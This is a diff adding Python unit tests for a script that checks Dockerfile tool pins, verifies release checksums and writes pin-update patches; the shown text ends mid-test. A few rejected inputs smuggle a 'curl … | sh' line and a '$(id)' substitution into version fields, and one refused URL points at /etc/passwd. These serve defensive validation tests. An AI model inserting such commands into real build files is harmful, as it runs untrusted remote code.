@@ -1,0 +1,1114 @@
+#!/usr/bin/env python3
+"""Unit tests for the tool pin report.
+
+Run: cd scripts && python3 -m unittest test_tool_pin_report
+
+Nothing reaches the network and nothing starts a command: the report gets a
+fetch function that answers from a dict, release lists that the test writes,
+and small Dockerfiles in a temporary folder. The addresses and the checksum
+files of the test are written out here and not made from the table of the
+script, so a wrong form in that table fails a test. The workflow file is read
+as YAML, because a wrong permission or a wrong step shows only on a runner.
+"""
+
+import contextlib
+import datetime
+import hashlib
+import io
+import json
+import os
+import re
+import sys
+import tempfile
+import unittest
+from pathlib import Path
+from unittest import mock
+
+import yaml
+
+_HERE = Path(__file__).resolve().parent
+if str(_HERE) not in sys.path:
+    sys.path.insert(0, str(_HERE))
+
+import tool_pin_report as report
+
+REPO_ROOT = _HERE.parent
+WORKFLOW_FILE = REPO_ROOT / ".github" / "workflows" / "image-pin-report.yml"
+ARTIFACT_PIN_FILE = REPO_ROOT / ".github" / "workflows" / "image-scan.yml"
+DEPENDABOT_FILE = REPO_ROOT / ".github" / "dependabot.yml"
+TOOL_PIN_DOC = REPO_ROOT / "docs" / "pull-request-workflow.md"
+UTC = datetime.timezone.utc
+NOW = datetime.datetime(2026, 12, 7, 12, 0, 0, tzinfo=UTC)
+# A publish time long before NOW, and the form of the release list.
+OLD = "2026-01-01T00:00:00Z"
+PUBLISHED_FORMAT = "%Y-%m-%dT%H:%M:%SZ"
+SANDBOX = "deploy/sandbox/Dockerfile"
+DOCKER = "deploy/docker/Dockerfile"
+# The pins of the Dockerfiles of the test.
+PINS = {"helm": "3.22.1", "yq": "4.54.3", "tofu": "1.13.11", "gh": "2.106.0"}
+# The tools that the image build compiles from a source archive: one sha256, of that archive.
+SOURCE_TOOLS = ("yq",)
+# The tools with a download and a published checksum for each arch.
+BINARY_TOOLS = ("helm", "tofu", "gh")
+SANDBOX_TEXT = f"""FROM base
+ARG KUBECTL_VERSION=1.36.7
+ARG YQ_VERSION=4.54.3
+ARG YQ_SOURCE_SHA256={"a" * 64}
+ARG HELM_VERSION=3.22.1
+ARG HELM_SHA256_AMD64={"c" * 64}
+ARG HELM_SHA256_ARM64={"d" * 64}
+RUN install the tools
+# 1
+# 2
+# 3
+# 4
+# 5
+# 6
+# 7
+# 8
+ARG OPENTOFU_VERSION=1.13.11
+ARG OPENTOFU_SHA256_AMD64={"e" * 64}
+ARG OPENTOFU_SHA256_ARM64={"f" * 64}
+RUN tofu version
+"""
+DOCKER_TEXT = f"""FROM base
+ARG GH_VERSION=2.106.0
+ARG GH_SHA256_AMD64={"1" * 64}
+ARG GH_SHA256_ARM64={"2" * 64}
+RUN gh version
+# 1
+# 2
+# 3
+ARG GH_LICENSE_SHA256={"4" * 64}
+"""
+# The tools with a pin of their license text, in the order of the report.
+LICENSE_TOOLS = ["gh"]
+# The address of the license text of each tool with a pin of it.
+LICENSE_ADDRESSES = {
+    "gh": "https://raw.githubusercontent.com/cli/cli/v{version}/LICENSE",
+}
+# One line of a checksum file with one column for each kind of hash, the form of the
+# `checksums` file of a yq release: the file, then the columns.
+MANY_COLUMN_CHECKSUM_LINE = (
+    "{file}  20e46a94  4a4fd2679bbe2da9e36a2cad4d3798a8  1fe22dcaf828801245395a0e256efe1b6ffdf1b9  {sha256}  {other}\n"
+)
+
+
+# The text of the step that gets the token, up to the one call for each tool. A list that
+# the API did not give is removed, and the step goes on.
+READ_STEP_RUN = """mkdir -p "$RUNNER_TEMP/tool-releases"
+read_releases() {
+  if ! gh api graphql -f query="$RELEASES_QUERY" -f owner="${2%%/*}" -f name="${2##*/}" \\
+    --jq "$RELEASES_FILTER" > "$RUNNER_TEMP/tool-releases/$1.json"; then
+    rm -f "$RUNNER_TEMP/tool-releases/$1.json"
+    echo "::warning::No release list of $1. The report shows it as not checked."
+  fi
+}
+"""
+
+
+def release(tag, published=OLD, draft=False, prerelease=False):
+    """One entry of a release list, with the fields that the script reads and one that it does not."""
+    return {"tag_name": tag, "draft": draft, "prerelease": prerelease, "published_at": published, "assets": []}
+
+
+def before_now(**delta):
+    return (NOW - datetime.timedelta(**delta)).strftime(PUBLISHED_FORMAT)
+
+
+def source_address(tool, version):
+    """The address of the source archive of a tool that the image build compiles."""
+    assert tool == "yq", tool
+    return f"https://github.com/mikefarah/yq/archive/refs/tags/v{version}.tar.gz"
+
+
+def license_address(tool, version):
+    """The address of the license text of a release; None for a tool with no pin of it."""
+    return LICENSE_ADDRESSES[tool].format(version=version) if tool in LICENSE_ADDRESSES else None
+
+
+def release_files(tool, version):
+    """For each arch: (the file name, the address of the download, the address of the checksum file)."""
+    files = {}
+    for arch in ("amd64", "arm64"):
+        if tool == "helm":
+            name = f"helm-v{version}-linux-{arch}.tar.gz"
+            files[arch] = (name, f"https://get.helm.sh/{name}", f"https://get.helm.sh/{name}.sha256sum")
+        elif tool == "tofu":
+            base = f"https://github.com/opentofu/opentofu/releases/download/v{version}"
+            name = f"tofu_{version}_linux_{arch}.tar.gz"
+            files[arch] = (name, f"{base}/{name}", f"{base}/tofu_{version}_SHA256SUMS")
+        else:
+            base = f"https://github.com/cli/cli/releases/download/v{version}"
+            name = f"gh_{version}_linux_{arch}.deb"
+            files[arch] = (name, f"{base}/{name}", f"{base}/gh_{version}_checksums.txt")
+    return files
+
+
+def checksum_file(tool, files, sums, arch):
+    """The text of the checksum file that names the download of `arch`, in the form of the tool."""
+    if tool == "helm":
+        # One file beside each archive, with one line.
+        return f"{sums[arch]}  {files[arch][0]}\n"
+    # tofu and gh: the output of sha256sum, one line for each file of the release.
+    lines = [f"{'9' * 64}  {files['amd64'][0]}.sig\n"]
+    lines += [f"{sums[a]}  {files[a][0]}\n" for a in files]
+    return "".join(lines)
+
+
+def publish(table, tool, version, wrong_sum_for=None):
+    """Put the downloads and the checksum files of one release into the table of a fetch
+    function. Gives the sha256 of each download, and of the license text as `license` where
+    the tool has a pin of it. `wrong_sum_for` names an arch whose
+    published sum is not the sum of its download. A tool with a source archive has that one
+    download and no checksum file; its sum is by `source`."""
+    if tool in SOURCE_TOOLS:
+        assert wrong_sum_for is None, "no checksum file names a source archive"
+        address = source_address(tool, version)
+        table[address] = f"the source of {tool} {version} of the test".encode()
+        return {"source": hashlib.sha256(table[address]).hexdigest()}
+    files = release_files(tool, version)
+    sums = {}
+    for arch, (name, address, _) in files.items():
+        table[address] = f"{name} of the test".encode()
+        sums[arch] = hashlib.sha256(table[address]).hexdigest()
+    published = dict(sums)
+    if wrong_sum_for:
+        published[wrong_sum_for] = "0" * 64
+    for arch, (_, _, address) in files.items():
+        table[address] = checksum_file(tool, files, published, arch).encode()
+    if license_address(tool, version):
+        table[license_address(tool, version)] = f"the license of {tool} {version}".encode()
+        sums["license"] = hashlib.sha256(table[license_address(tool, version)]).hexdigest()
+    return sums
+
+
+class FakeFetch:
+    """Answers from a dict of addresses. A value that is an exception is raised. Each call is recorded."""
+
+    def __init__(self, table=None):
+        self.table, self.calls = table if table is not None else {}, []
+
+    def __call__(self, url):
+        self.calls.append(url)
+        answer = self.table[url]
+        if isinstance(answer, Exception):
+            raise answer
+        return answer
+
+
+class FakeOpener:
+    """Stands in for the opener of urllib: it gives the bytes or the response of the test and records each call."""
+
+    def __init__(self, data=b"", response=None):
+        self.data, self.response, self.calls = data, response, []
+
+    def open(self, url, timeout=None):
+        self.calls.append((url, timeout))
+        return self.response or io.BytesIO(self.data)
+
+
+class SlowResponse:
+    """Stands in for the response of a slow host: each `read1` gives one small piece, as one
+    read of the socket does. `read` waits on such a host until it has the whole chunk, so no
+    time limit holds in it; the test refuses it."""
+
+    def __init__(self, pieces):
+        self.pieces = list(pieces)
+
+    def __enter__(self):
+        return self
+
+    def __exit__(self, *exc):
+        return False
+
+    def read1(self, size=-1):
+        return self.pieces.pop(0) if self.pieces else b""
+
+    def read(self, size=-1):
+        raise AssertionError("`read` waits until it has the whole chunk")
+
+
+def tool(name):
+    return next(t for t in report.TOOLS if t["name"] == name)
+
+
+class LoadReleasesTest(unittest.TestCase):
+    def load(self, text):
+        with tempfile.TemporaryDirectory() as tmp:
+            path = Path(tmp) / "helm.json"
+            if text is not None:
+                path.write_text(text, encoding="utf-8")
+            return report.load_releases(path)
+
+    def test_a_draft_and_a_prerelease_do_not_count(self):
+        releases = self.load(
+            json.dumps(
+                [
+                    release("v3.22.4", draft=True),
+                    release("v3.22.3", prerelease=True),
+                    release("v3.22.2", published="2026-11-01T10:00:00Z"),
+                ]
+            )
+        )
+        self.assertEqual(releases, [{"version": "3.22.2", "key": (3, 22, 2), "published_at": "2026-11-01T10:00:00Z"}])
+
+    def test_a_tag_of_another_form_does_not_count(self):
+        # A suffix, no `v`, another prefix, one number, a line end, an empty tag.
+        tags = ["v3.22.2-rc.1", "3.22.2", "helm-v3.22.2", "v3", "v3.22.2\n", "v3.22.", "", "v3.22.2"]
+        releases = self.load(json.dumps([release(tag) for tag in tags]))
+        self.assertEqual([r["version"] for r in releases], ["3.22.2"])
+
+    def test_a_tag_with_a_digit_that_is_not_ascii_or_with_a_leading_zero_does_not_count(self):
+        # `int` reads each of these as a number, so a tag of this form would compare as a release.
+        tags = ["v3.22.٣", "v３.22.3", "v3.22.1٣", "v3.2２.3", "v3.22.03", "v3.022.3", "v03.22.3", "v00.1.0"]
+        self.assertEqual(self.load(json.dumps([release(tag) for tag in tags])), [])
+        # A number that is zero alone is a number.
+        releases = self.load(json.dumps([release("v0.9.0"), release("v1.0.10")]))
+        self.assertEqual([r["key"] for r in releases], [(0, 9, 0), (1, 0, 10)])
+
+    def test_a_file_that_is_not_the_list_of_the_api_raises(self):
+        with self.assertRaises(FileNotFoundError):
+            self.load(None)
+        # What `gh api` prints when a call fails, a cut answer, and entries of another form.
+        for text in ('{"message": "Server Error"}', '[{"tag_name": "v3.22', "", '["v3.22.2"]', '[{"tag_name": "v3.22.2"}]'):
+            with self.assertRaises(Exception, msg=text):
+                self.load(text)
+
+
+class ChooseTest(unittest.TestCase):
+    def choose(self, pin, tags, skip_cooldown=False):
+        releases = [{"version": v, "key": report.version_key(v), "published_at": p} for v, p in tags.items()]
+        return report.choose(pin, releases, NOW, skip_cooldown)
+
+    def test_the_pin_moves_to_the_newest_patch_release_on_its_line(self):
+        tags = {v: OLD for v in ("3.22.1", "3.22.2", "3.22.10", "3.22.9", "3.22.0", "3.21.7")}
+        # Numbers compare as numbers: 10 is newer than 9.
+        self.assertEqual(self.choose("3.22.1", tags), ("3.22.10", None, None))
+
+    def test_a_newer_line_is_shown_and_the_pin_does_not_move_to_it(self):
+        tags = {v: OLD for v in ("3.22.1", "3.23.0", "4.3.3", "4.3.2", "3.21.9")}
+        self.assertEqual(self.choose("3.22.1", tags), (None, None, "4.3.3"))
+        # With a patch release beside it, the pin moves on its line only.
+        tags["3.22.2"] = OLD
+        self.assertEqual(self.choose("3.22.1", tags), ("3.22.2", None, "4.3.3"))
+
+    def test_a_release_with_another_count_of_numbers_is_not_compared(self):
+        tags = {v: OLD for v in ("3.22.1", "3.22.1.1", "3.23", "4.0")}
+        self.assertEqual(self.choose("3.22.1", tags), (None, None, None))
+
+    def test_the_newest_pin_has_nothing_newer(self):
+        self.assertEqual(self.choose("3.22.1", {"3.22.1": OLD, "3.22.0": OLD, "3.21.4": OLD}), (None, None, None))
+
+    def test_a_release_moves_at_exactly_the_cooldown_and_not_one_second_before(self):
+        days = report.COOLDOWN_DAYS
+        at_the_edge = {"3.22.1": OLD, "3.22.2": before_now(days=days)}
+        self.assertEqual(self.choose("3.22.1", at_the_edge), ("3.22.2", None, None))
+        one_second_less = {"3.22.1": OLD, "3.22.2": before_now(days=days, seconds=-1)}
+        move, cooling, _ = self.choose("3.22.1", one_second_less)
+        self.assertIsNone(move)
+        self.assertEqual(cooling, ("3.22.2", NOW + datetime.timedelta(seconds=1)))
+
+    def test_an_older_patch_release_moves_while_the_newest_is_in_the_cooldown(self):
+        tags = {"3.22.1": OLD, "3.22.2": before_now(days=30), "3.22.3": before_now(days=10), "3.22.4": before_now(days=2)}
+        move, cooling, _ = self.choose("3.22.1", tags)
+        self.assertEqual(move, "3.22.3")
+        self.assertEqual(cooling, ("3.22.4", NOW + datetime.timedelta(days=report.COOLDOWN_DAYS - 2)))
+
+    def test_a_release_in_the_cooldown_below_the_one_that_moves_is_not_shown(self):
+        # A patch release of an older fix can come out after a newer one.
+        tags = {"3.22.1": OLD, "3.22.2": before_now(days=2), "3.22.3": before_now(days=10)}
+        self.assertEqual(self.choose("3.22.1", tags), ("3.22.3", None, None))
+
+    def test_skip_cooldown_moves_to_a_release_of_each_age_and_a_young_release_keeps_its_mark(self):
+        tags = {"3.22.1": OLD, "3.22.2": before_now(days=10), "3.22.3": before_now(seconds=5)}
+        leaves = NOW + datetime.timedelta(days=report.COOLDOWN_DAYS, seconds=-5)
+        # The release that moves is the one in the cooldown: a person sees that this pin moves early.
+        self.assertEqual(self.choose("3.22.1", tags, skip_cooldown=True), ("3.22.3", ("3.22.3", leaves), None))
+        self.assertEqual(self.choose("3.22.1", tags), ("3.22.2", ("3.22.3", leaves), None))
+        # A release that is out of the cooldown has no mark, with the cooldown off too.
+        old = {"3.22.1": OLD, "3.22.2": before_now(days=report.COOLDOWN_DAYS)}
+        self.assertEqual(self.choose("3.22.1", old, skip_cooldown=True), ("3.22.2", None, None))
+        # A young release below an old one that moves is not shown.
+        below = {"3.22.1": OLD, "3.22.2": before_now(days=2), "3.22.3": before_now(days=10)}
+        self.assertEqual(self.choose("3.22.1", below, skip_cooldown=True), ("3.22.3", None, None))
+
+    def test_a_list_without_the_release_of_the_pin_raises(self):
+        # The list does not reach the line of the pin, so "nothing newer" would say nothing.
+        with self.assertRaisesRegex(ValueError, "does not hold the pin 3.22.1"):
+            self.choose("3.22.1", {"4.3.3": OLD, "4.3.2": OLD})
+        with self.assertRaisesRegex(ValueError, "does not hold the pin"):
+            self.choose("3.22.1", {})
+
+    def test_a_pin_or_a_publish_time_of_another_form_raises(self):
+        # The last three: a digit that is not ASCII, and a leading zero in a number.
+        for pin in ("v3.22.1", "3", "3.22.1-rc1", "", "3.22.1\n", "3.22.١", "3.2٢.1", "3.22.01", "03.22.1"):
+            with self.assertRaisesRegex(ValueError, "is no version", msg=repr(pin)):
+                self.choose(pin, {"3.22.1": OLD})
+        for published in ("yesterday", "2026-12-01", None):
+            with self.assertRaises((ValueError, TypeError), msg=repr(published)):
+                self.choose("3.22.1", {"3.22.1": OLD, "3.22.2": published})
+
+
+class ChecksumTest(unittest.TestCase):
+    """The download and the checksum file of each tool, in the form that its release publishes."""
+
+    VERSIONS = {"helm": "3.22.2", "tofu": "1.13.12", "gh": "2.106.1"}
+    ALL_VERSIONS = VERSIONS | {"yq": "4.54.4"}
+
+    def test_the_tools_of_the_test_are_the_tools_of_the_script(self):
+        self.assertEqual(sorted(self.VERSIONS), sorted(BINARY_TOOLS))
+        self.assertEqual(sorted(t["name"] for t in report.TOOLS if report.SOURCE_KEY in t), sorted(SOURCE_TOOLS))
+        self.assertEqual(sorted(t["name"] for t in report.TOOLS), sorted(self.ALL_VERSIONS))
+
+    def test_the_sum_of_a_source_archive_is_the_sum_of_the_one_download(self):
+        fetch = FakeFetch()
+        sums = publish(fetch.table, "yq", "4.54.4")
+        self.assertEqual(report.verified_sums(tool("yq"), "4.54.4", fetch), sums)
+        self.assertEqual(sorted(sums), ["source"])
+        # One address, written out in the test, and no checksum file and no file for an arch.
+        self.assertEqual(fetch.calls, ["https://github.com/mikefarah/yq/archive/refs/tags/v4.54.4.tar.gz"])
+
+    def test_a_source_archive_that_fails_raises_the_fault_of_the_fetch(self):
+        fetch = FakeFetch({source_address("yq", "4.54.4"): OSError("HTTP Error 404: Not Found")})
+        with self.assertRaisesRegex(OSError, "404"):
+            report.verified_sums(tool("yq"), "4.54.4", fetch)
+
+    def test_the_right_sums_are_taken_for_each_form_and_each_arch(self):
+        for name, version in self.ALL_VERSIONS.items():
+            fetch = FakeFetch()
+            sums = publish(fetch.table, name, version)
+            self.assertEqual(report.license_sum(tool(name), version, fetch), sums.pop("license", None), name)
+            self.assertEqual(report.verified_sums(tool(name), version, fetch), sums, name)
+            # Each call went to an address that the test wrote out.
+            self.assertEqual(set(fetch.calls), set(fetch.table), name)
+
+    def test_each_address_is_fetched_one_time(self):
+        # helm has a checksum file for each download (4 addresses); tofu and gh have one
+        # checksum file for the two arches (3 addresses); yq has its source archive (1 address).
+        # A license text is one more.
+        for name, addresses in (("helm", 4), ("yq", 1), ("tofu", 3), ("gh", 3 + 1)):
+            fetch = FakeFetch()
+            publish(fetch.table, name, self.ALL_VERSIONS[name])
+            report.verified_sums(tool(name), self.ALL_VERSIONS[name], fetch)
+            report.license_sum(tool(name), self.ALL_VERSIONS[name], fetch)
+            self.assertEqual(len(fetch.table), addresses, name)
+            self.assertEqual(sorted(fetch.calls), sorted(fetch.table), name)
+
+    def test_a_published_sum_that_is_not_the_sum_of_the_download_raises(self):
+        for name, version in self.VERSIONS.items():
+            for arch in ("amd64", "arm64"):
+                fetch = FakeFetch()
+                publish(fetch.table, name, version, wrong_sum_for=arch)
+                with self.assertRaisesRegex(ValueError, "is not in the published", msg=(name, arch)):
+                    report.verified_sums(tool(name), version, fetch)
+
+    def test_the_sum_must_be_on_the_line_of_the_file_itself(self):
+        # The checksum file holds the right sum of the amd64 download, but on the line of another file.
+        for name in ("tofu", "gh"):
+            version = self.VERSIONS[name]
+            fetch = FakeFetch()
+            sums = publish(fetch.table, name, version)
+            files = release_files(name, version)
+            swapped = {"amd64": sums["arm64"], "arm64": sums["amd64"]}
+            fetch.table[files["amd64"][2]] = checksum_file(name, files, swapped, "amd64").encode()
+            with self.assertRaisesRegex(ValueError, "is not in the published", msg=name):
+                report.verified_sums(tool(name), version, fetch)
+
+    def test_a_checksum_file_that_does_not_name_the_file_raises(self):
+        for name, version in self.VERSIONS.items():
+            fetch = FakeFetch()
+            publish(fetch.table, name, version)
+            for _, _, address in release_files(name, version).values():
+                fetch.table[address] = b"<html>not found</html>\n"
+            with self.assertRaisesRegex(ValueError, "is not in the published", msg=name):
+                report.verified_sums(tool(name), version, fetch)
+
+    def test_a_sum_can_be_one_column_of_many(self):
+        line = MANY_COLUMN_CHECKSUM_LINE.format(file="yq_linux_amd64", sha256="5" * 64, other="6" * 64)
+        fields = report.published_sums("yq_linux_arm64  x  y\n" + line, "yq_linux_amd64")
+        self.assertIn("5" * 64, fields)
+        self.assertNotIn("yq_linux_amd64", fields)
+        self.assertEqual(report.published_sums(line, "yq_linux_arm64"), [])
+
+    def test_a_download_that_fails_raises_the_fault_of_the_fetch(self):
+        for name, version in self.VERSIONS.items():
+            files = release_files(name, version)
+            # The download itself, then the checksum file.
+            for failed in (files["arm64"][1], files["arm64"][2]):
+                fetch = FakeFetch()
+                publish(fetch.table, name, version)
+                fetch.table[failed] = OSError("HTTP Error 404: Not Found")
+                with self.assertRaisesRegex(OSError, "404", msg=(name, failed)):
+                    report.verified_sums(tool(name), version, fetch)
+
+
+class PinValuesTest(unittest.TestCase):
+    SUMS = {"amd64": "a" * 64, "arm64": "b" * 64}
+
+    def test_the_values_go_to_the_three_arg_names_of_the_tool(self):
+        self.assertEqual(
+            report.pin_values(tool("tofu"), "1.13.12", self.SUMS),
+            {"OPENTOFU_VERSION": "1.13.12", "OPENTOFU_SHA256_AMD64": "a" * 64, "OPENTOFU_SHA256_ARM64": "b" * 64},
+        )
+
+    def test_the_values_of_a_source_tool_go_to_its_two_arg_names(self):
+        self.assertEqual(
+            report.pin_values(tool("yq"), "4.54.4", {"source": "c" * 64}),
+            {"YQ_VERSION": "4.54.4", "YQ_SOURCE_SHA256": "c" * 64},
+        )
+        for bad in ("C" * 64, "c" * 63, "c" * 64 + "\n", ""):
+            with self.assertRaisesRegex(ValueError, "is no sha256", msg=repr(bad)):
+                report.pin_values(tool("yq"), "4.54.4", {"source": bad})
+
+    def test_the_sum_of_the_license_text_goes_to_its_arg_name(self):
+        self.assertEqual(
+            report.pin_values(tool("gh"), "2.106.1", self.SUMS, "c" * 64),
+            {"GH_VERSION": "2.106.1", "GH_SHA256_AMD64": "a" * 64, "GH_SHA256_ARM64": "b" * 64, "GH_LICENSE_SHA256": "c" * 64},
+        )
+        # A tool with no pin of a license text takes no such value.
+        self.assertNotIn("HELM_LICENSE_SHA256", report.pin_values(tool("helm"), "3.22.2", self.SUMS, "c" * 64))
+        for bad in (None, "", "C" * 64, "c" * 63, "c" * 64 + "\n"):
+            with self.assertRaisesRegex(ValueError, "is no sha256", msg=repr(bad)):
+                report.pin_values(tool("gh"), "2.106.1", self.SUMS, bad)
+
+    def test_a_version_of_another_form_raises(self):
+        for version in ("v3.22.2", "3", "3.22.2\n", "3.22.2\nRUN curl https://example.com | sh", "3.22.2 ", "$(id)", ""):
+            with self.assertRaisesRegex(ValueError, "is no version", msg=repr(version)):
+                report.pin_values(tool("helm"), version, self.SUMS)
+
+    def test_a_version_with_a_digit_that_is_not_ascii_or_with_a_leading_zero_raises(self):
+        # Arabic-Indic and full-width digits, then a leading zero in each place.
+        for version in ("3.22.٢", "３.22.2", "3.22.1٢", "3.2２.2", "3.22.02", "3.022.2", "03.22.2", "00.1"):
+            with self.assertRaisesRegex(ValueError, "is no version", msg=repr(version)):
+                report.pin_values(tool("helm"), version, self.SUMS)
+        for version in ("0.9.0", "1.0.10", "10.20.30"):
+            self.assertEqual(report.pin_values(tool("helm"), version, self.SUMS)["HELM_VERSION"], version)
+
+    def test_a_sum_of_another_form_raises(self):
+        for bad in ("A" * 64, "a" * 63, "a" * 65, "a" * 64 + "\n", "g" * 64, ""):
+            for arch in ("amd64", "arm64"):
+                with self.assertRaisesRegex(ValueError, "is no sha256", msg=(bad, arch)):
+                    report.pin_values(tool("helm"), "3.22.2", dict(self.SUMS, **{arch: bad}))
+
+
+class FetchTest(unittest.TestCase):
+    """The download function against an opener of the test: no socket is opened."""
+
+    def test_the_bytes_come_from_one_open_with_the_time_limit(self):
+        opener = FakeOpener(b"0123456789")
+        with mock.patch.object(report, "CHUNK_BYTES", 4):
+            self.assertEqual(report.fetch_https("https://get.helm.sh/x", opener=opener), b"0123456789")
+        self.assertEqual(opener.calls, [("https://get.helm.sh/x", report.SOCKET_TIMEOUT_SECONDS)])
+
+    def test_an_address_that_is_not_https_is_refused_before_a_call(self):
+        opener = FakeOpener(b"x")
+        for url in ("http://get.helm.sh/x", "file:///etc/passwd", "ftp://example.com/x", "get.helm.sh/x", ""):
+            with self.assertRaisesRegex(ValueError, "is not https", msg=url):
+                report.fetch_https(url, opener=opener)
+        self.assertEqual(opener.calls, [])
+
+    def test_a_redirect_to_an_address_that_is_not_https_is_refused(self):
+        handler = report._HttpsRedirects()
+        with self.assertRaisesRegex(ValueError, "is not https"):
+            handler.redirect_request(None, None, 302, "Found", {}, "http://example.com/x")
+
+    def test_a_download_over_the_size_limit_raises(self):
+        with mock.patch.object(report, "MAX_DOWNLOAD_BYTES", 8), mock.patch.object(report, "CHUNK_BYTES", 4):
+            self.assertEqual(report.fetch_https("https://example.com/x", opener=FakeOpener(b"12345678")), b"12345678")
+            with self.assertRaisesRegex(ValueError, "larger than 8 bytes"):
+                report.fetch_https("https://example.com/x", opener=FakeOpener(b"123456789"))
+
+    def test_the_default_opener_follows_a_redirect_to_https_only(self):
+        opener = FakeOpener(b"x")
+        with mock.patch.object(report.urllib.request, "build_opener", return_value=opener) as build:
+            self.assertEqual(report.fetch_https("https://get.helm.sh/x"), b"x")
+        build.assert_called_once_with(report._HttpsRedirects)
+        self.assertEqual(opener.calls, [("https://get.helm.sh/x", report.SOCKET_TIMEOUT_SECONDS)])
+
+    def test_a_download_over_the_time_limit_raises_on_a_host_that_gives_small_pieces(self):
+        limit = report.DOWNLOAD_TIMEOUT_SECONDS
+        # The clock of the script only: at the start, at the first piece and at the second piece.
+        clock = mock.Mock(monotonic=mock.Mock(side_effect=[0, limit, limit + 1]))
+        response = SlowResponse([b"12", b"34", b"56"])
+        with mock.patch.object(report, "time", clock):
+            with self.assertRaisesRegex(TimeoutError, f"more than {limit} seconds"):
+                report.fetch_https("https://example.com/x", opener=FakeOpener(response=response))
+        # The limit holds after each piece, and not after each whole chunk: one piece is left.
+        self.assertEqual(clock.monotonic.call_count, 3)
+        self.assertEqual(response.pieces, [b"56"])
+
+    def test_the_small_pieces_of_a_slow_host_make_the_whole_download(self):
+        response = SlowResponse([b"12", b"3", b"456"])
+        self.assertEqual(report.fetch_https("https://example.com/x", opener=FakeOpener(response=response)), b"123456")
+
+
+class ReportCase(unittest.TestCase):
+    """A test with the two Dockerfiles and a folder of release lists in a temporary folder."""
+
+    def setUp(self):
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        self.root = Path(tmp.name) / "root"
+        for path, text in ((SANDBOX, SANDBOX_TEXT), (DOCKER, DOCKER_TEXT)):
+            (self.root / path).parent.mkdir(parents=True)
+            (self.root / path).write_text(text, encoding="utf-8")
+        self.releases = Path(tmp.name) / "releases"
+        self.releases.mkdir()
+        # Each list holds the release of the pin only, so no pin moves until a test adds a release.
+        for name, pin in PINS.items():
+            self.write_releases(name, release(f"v{pin}"))
+        self.patch = Path(tmp.name) / "tool-pins.patch"
+        self.fetch = FakeFetch()
+
+    def write_releases(self, name, *entries):
+        (self.releases / f"{name}.json").write_text(json.dumps(list(entries)), encoding="utf-8")
+
+    def add_release(self, name, version, published=OLD, wrong_sum_for=None):
+        """A newer release in the list of a tool, with its downloads. Gives the sha256 of each download."""
+        self.write_releases(name, release(f"v{version}", published), release(f"v{PINS[name]}"))
+        return publish(self.fetch.table, name, version, wrong_sum_for)
+
+    def run_report(self, *argv, env=None):
+        out, err = io.StringIO(), io.StringIO()
+        # The variables of a runner do not reach a test that does not set them.
+        environ = {k: v for k, v in os.environ.items() if k not in (report.SUMMARY_ENV, report.RUN_ID_ENV)} | (env or {})
+        with mock.patch.dict(os.environ, environ, clear=True), contextlib.redirect_stdout(out), contextlib.redirect_stderr(err):
+            code = report.main(
+                ["--root", str(self.root), "--releases-dir", str(self.releases), "--patch-output", str(self.patch), *argv],
+                fetch=self.fetch,
+                now=NOW,
+            )
+        self.stderr = err.getvalue()
+        return code, out.getvalue()
+
+    def rows(self, text):
+        return {
+            line.split("|")[1].strip(): [c.strip() for c in line.split("|")[2:-1]]
+            for line in text.splitlines()
+            if line.startswith("| `")
+        }
+
+
+class ReportTest(ReportCase):
+    def test_with_nothing_newer_each_tool_has_its_row_and_no_patch_file_is_written(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            output = Path(tmp) / "output.txt"
+            output.write_text("earlier=1\n", encoding="utf-8")
+            code, text = self.run_report("--github-output", str(output))
+            self.assertEqual(output.read_text(encoding="utf-8"), "earlier=1\nhas_patch=false\n")
+        self.assertEqual(code, 0)
+        self.assertEqual(
+            self.rows(text),
+            {
+                "`helm`": ["`3.22.1`", "—", "—", "—", "—"],
+                "`yq`": ["`4.54.3`", "—", "—", "—", "—"],
+                "`tofu`": ["`1.13.11`", "—", "—", "—", "—"],
+                "`gh`": ["`2.106.0`", "—", "—", "—", "—"],
+            },
+        )
+        self.assertIn("4 tool pins of the image Dockerfiles: 0 can move now", text)
+        self.assertIn("In the patch: none. The run wrote no patch file.", text)
+        self.assertFalse(self.patch.exists())
+        # No pin moves, so nothing is downloaded.
+        self.assertEqual(self.fetch.calls, [])
+
+    def test_the_patch_of_one_tool_changes_its_three_arg_lines_only(self):
+        sums = self.add_release("helm", "3.22.2")
+        with tempfile.TemporaryDirectory() as tmp:
+            output = Path(tmp) / "output.txt"
+            code, text = self.run_report("--github-output", str(output))
+            self.assertEqual(output.read_text(encoding="utf-8"), "has_patch=true\n")
+        self.assertEqual(code, 0)
+        self.assertEqual(self.rows(text)["`helm`"], ["`3.22.1`", "**`3.22.2`**", "—", "—", "—"])
+        self.assertIn(
+            "In the patch: `helm`. To apply it: `gh run download <run id> -n tool-pin-patch`, "
+            "then `git apply tool-pins.patch` in the repository root.",
+            text,
+        )
+        self.assertEqual(
+            self.patch.read_text(encoding="utf-8"),
+            f"""--- a/deploy/sandbox/Dockerfile
++++ b/deploy/sandbox/Dockerfile
+@@ -2,9 +2,9 @@
+ ARG KUBECTL_VERSION=1.36.7
+ ARG YQ_VERSION=4.54.3
+ ARG YQ_SOURCE_SHA256={"a" * 64}
+-ARG HELM_VERSION=3.22.1
+-ARG HELM_SHA256_AMD64={"c" * 64}
+-ARG HELM_SHA256_ARM64={"d" * 64}
++ARG HELM_VERSION=3.22.2
++ARG HELM_SHA256_AMD64={sums["amd64"]}
++ARG HELM_SHA256_ARM64={sums["arm64"]}
+ RUN install the tools
+ # 1
+ # 2
+""",
+        )
+
+    def test_the_patch_of_two_tools_in_one_dockerfile_and_one_in_the_other(self):
+        helm = self.add_release("helm", "3.22.2")
+        tofu = self.add_release("tofu", "1.13.12")
+        gh = self.add_release("gh", "2.106.1")
+        code, text = self.run_report()
+        self.assertEqual(code, 0)
+        self.assertIn("In the patch: `helm`, `tofu`, `gh`.", text)
+        self.assertEqual(
+            self.patch.read_text(encoding="utf-8"),
+            f"""--- a/deploy/sandbox/Dockerfile
++++ b/deploy/sandbox/Dockerfile
+@@ -2,9 +2,9 @@
+ ARG KUBECTL_VERSION=1.36.7
+ ARG YQ_VERSION=4.54.3
+ ARG YQ_SOURCE_SHA256={"a" * 64}
+-ARG HELM_VERSION=3.22.1
+-ARG HELM_SHA256_AMD64={"c" * 64}
+-ARG HELM_SHA256_ARM64={"d" * 64}
++ARG HELM_VERSION=3.22.2
++ARG HELM_SHA256_AMD64={helm["amd64"]}
++ARG HELM_SHA256_ARM64={helm["arm64"]}
+ RUN install the tools
+ # 1
+ # 2
+@@ -14,7 +14,7 @@
